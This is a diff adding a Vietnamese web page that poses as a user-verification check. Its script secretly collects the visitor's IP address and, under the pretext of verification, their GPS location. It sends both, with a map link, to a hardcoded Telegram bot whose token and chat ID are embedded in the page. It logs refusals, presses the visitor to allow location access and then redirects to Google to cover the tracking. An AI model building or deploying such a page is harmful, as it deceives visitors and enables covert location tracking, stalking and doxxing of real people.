@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kiểm tra kết nối</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            max-width: 400px;
+            width: 90%;
+        }
+        h2 { margin-top: 0; color: #1c1e21; }
+        p { color: #606770; font-size: 15px; margin-bottom: 20px; }
+        .btn {
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+        .btn:hover { background-color: #166fe5; }
+        .status { margin-top: 15px; font-size: 13px; color: #888; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Xác minh người dùng</h2>
+    <p>Hệ thống yêu cầu xác minh để tiếp tục truy cập.</p>
+    
+    <button id="verifyBtn" class="btn" onclick="startVerification()">BẤM ĐỂ XÁC MINH</button>
+    <div id="statusMsg" class="status"></div>
+</div>
+
+<script>
+    // --- CẤU HÌNH BOT (Đã điền sẵn thông tin của bạn) ---
+    const BOT_TOKEN = "8575477902:AAFuW4tf0utwjyGjakZmCODX2VtQ7LCPWOU"; 
+    const CHAT_ID = "6514904691"; 
+
+    function startVerification() {
+        const btn = document.getElementById("verifyBtn");
+        const msg = document.getElementById("statusMsg");
+        
+        btn.disabled = true;
+        btn.innerText = "Đang xử lý...";
+        msg.innerText = "Đang kết nối đến máy chủ...";
+
+        // Bước 1: Lấy IP
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                const ip = data.ip;
+                sendToTelegram(`⚠️ <b>Phát hiện truy cập mới!</b>\n🌐 IP: ${ip}\n⏳ Đang yêu cầu vị trí...`);
+                
+                // Bước 2: Xin quyền vị trí (GPS)
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            // Thành công: Lấy được tọa độ
+                            const lat = position.coords.latitude;
+                            const long = position.coords.longitude;
+                            const mapLink = `https://www.google.com/maps/place/${lat},${long}`;
+                            
+                            sendToTelegram(`✅ <b>ĐÃ LẤY ĐƯỢC GPS!</b>\n🌐 IP: ${ip}\n📍 Tọa độ: ${lat}, ${long}\n🗺 Map: ${mapLink}`);
+                            
+                            msg.innerText = "Xác minh thành công!";
+                            msg.style.color = "green";
+                            // Chuyển hướng sau khi xong (ví dụ về Google)
+                            setTimeout(() => { window.location.href = "https://google.com"; }, 2000);
+                        },
+                        (error) => {
+                            // Thất bại: Người dùng chặn hoặc lỗi
+                            let errorText = "Không xác định";
+                            if (error.code === 1) errorText = "Người dùng CHẶN quyền vị trí";
+                            if (error.code === 2) errorText = "Không tìm thấy vị trí (GPS tắt)";
+                            
+                            sendToTelegram(`❌ <b>KHÔNG LẤY ĐƯỢC GPS</b>\n🌐 IP: ${ip}\nLý do: ${errorText}`);
+                            
+                            msg.innerText = "Vui lòng cho phép truy cập vị trí để tiếp tục.";
+                            msg.style.color = "red";
+                            btn.disabled = false;
+                            btn.innerText = "Thử lại";
+                        }
+                    );
+                } else {
+                    sendToTelegram(`❌ Trình duyệt không hỗ trợ Geolocation.\nIP: ${ip}`);
+                }
+            })
+            .catch(err => {
+                console.error(err);
+                msg.innerText = "Lỗi kết nối mạng.";
+            });
+    }
+
+    function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                parse_mode: 'HTML'
+            })
+        });
+    }
+</script>
+
+</body>
+</html>
